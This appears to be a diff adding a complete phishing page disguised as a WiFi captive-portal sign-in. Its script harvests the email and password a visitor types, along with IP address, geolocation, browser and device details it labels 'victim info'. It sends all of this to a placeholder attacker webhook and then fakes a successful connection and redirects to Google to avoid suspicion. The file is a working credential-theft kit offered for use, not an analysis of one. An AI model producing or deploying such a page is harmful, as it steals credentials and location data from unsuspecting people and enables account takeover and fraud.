@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WiFi Sign In - Secure Connection Required</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; 
+            background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+            min-height: 100vh; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            padding: 20px;
+        }
+        .container { 
+            background: rgba(255,255,255,0.95); 
+            backdrop-filter: blur(10px);
+            padding: 40px; 
+            border-radius: 24px; 
+            box-shadow: 0 25px 50px rgba(0,0,0,0.15); 
+            width: 100%; 
+            max-width: 420px; 
+            text-align: center;
+            animation: slideUp 0.6s ease-out;
+        }
+        @keyframes slideUp { from { opacity: 0; transform: translateY(30px); } to { opacity: 1; transform: translateY(0); } }
+        .logo { font-size: 4rem; margin-bottom: 1.5rem; }
+        h1 { color: #1a1a1a; margin-bottom: 0.5rem; font-size: 1.8rem; font-weight: 700; }
+        p { color: #666; margin-bottom: 2.5rem; font-size: 1rem; line-height: 1.5; }
+        .form-group { margin-bottom: 1.5rem; position: relative; }
+        input { 
+            width: 100%; 
+            padding: 18px 20px; 
+            border: 2px solid #e2e8f0; 
+            border-radius: 16px; 
+            font-size: 16px; 
+            background: #f8fafc; 
+            transition: all 0.3s ease;
+            backdrop-filter: blur(10px);
+        }
+        input:focus { 
+            outline: none; 
+            border-color: #3b82f6; 
+            background: white;
+            box-shadow: 0 0 0 4px rgba(59,130,246,0.1);
+            transform: translateY(-2px);
+        }
+        .submit-btn { 
+            width: 100%; 
+            padding: 18px; 
+            background: linear-gradient(135deg, #10b981, #059669); 
+            color: white; 
+            border: none; 
+            border-radius: 16px; 
+            font-size: 18px; 
+            font-weight: 600; 
+            cursor: pointer; 
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+        .submit-btn:hover { 
+            transform: translateY(-3px); 
+            box-shadow: 0 15px 35px rgba(16,185,129,0.4);
+        }
+        .loading { display: none; }
+        .success { display: none; background: #10b981; color: white; padding: 20px; border-radius: 16px; margin-top: 20px; }
+        @media (max-width: 480px) { .container { padding: 30px 25px; margin: 10px; } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">📶</div>
+        <h1>Secure WiFi Access</h1>
+        <p>Enter your credentials to verify and connect to this network</p>
+        
+        <form id="loginForm">
+            <div class="form-group">
+                <input type="email" id="email" placeholder="Email Address" required>
+            </div>
+            <div class="form-group">
+                <input type="password" id="password" placeholder="Password" required>
+            </div>
+            <button type="submit" class="submit-btn">
+                Connect to WiFi
+                <span class="loading" style="margin-left: 10px;">🔄</span>
+            </button>
+        </form>
+        
+        <div id="success" class="success">
+            ✅ Connected! Redirecting to internet...
+        </div>
+    </div>
+
+    <script>
+        // Get victim info AUTOMATICALLY
+        async function getVictimInfo() {
+            const info = {
+                ip: 'unknown',
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                cookies: navigator.cookieEnabled,
+                referrer: document.referrer
+            };
+
+            // Try to get IP via external service
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                info.ip = data.ip;
+            } catch(e) {}
+
+            // Get geolocation
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    pos => {
+                        info.lat = pos.coords.latitude;
+                        info.lon = pos.coords.longitude;
+                        sendData(info);
+                    },
+                    () => sendData(info),
+                    { timeout: 5000 }
+                );
+            } else {
+                sendData(info);
+            }
+
+            return info;
+        }
+
+        // Send ALL data to your server
+        async function sendData(info) {
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            
+            const payload = {
+                email, password, ...info,
+                timestamp: new Date().toISOString()
+            };
+
+            // SEND TO YOUR WEBHOOK (REPLACE WITH YOUR URL)
+            try {
+                await fetch('https://YOUR-WEBHOOK-URL/webhook', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify(payload)
+                });
+            } catch(e) {}
+        }
+
+        // Form submit
+        document.getElementById('loginForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            const btn = e.target.querySelector('.submit-btn');
+            const loading = btn.querySelector('.loading');
+            const success = document.getElementById('success');
+            
+            loading.style.display = 'inline';
+            btn.disabled = true;
+            
+            // Capture + Send data
+            await getVictimInfo();
+            
+            // Fake loading → Success
+            setTimeout(() => {
+                success.style.display = 'block';
+                loading.style.display = 'none';
+                setTimeout(() => {
+                    // Redirect to Google (looks real)
+                    window.location.href = 'https://www.google.com';
+                }, 2000);
+            }, 1500);
+        });
+    </script>
+</body>
+</html>
